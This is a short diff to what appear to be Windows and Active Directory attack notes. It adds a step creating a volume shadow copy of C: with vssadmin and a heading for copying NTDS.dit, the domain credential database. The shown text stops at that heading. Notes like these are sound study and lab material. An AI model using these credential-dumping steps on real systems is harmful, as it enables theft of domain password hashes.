@@ -64,3 +64,10 @@ net localgroup
 ```bash
 net user bwilliamson
 ```
+
+#### Creating shadow copy of `C:`
+```bash
+vssadmin CREATE SHADOW /For=C:
+```
+
+#### Copying `NTDS.dit` 
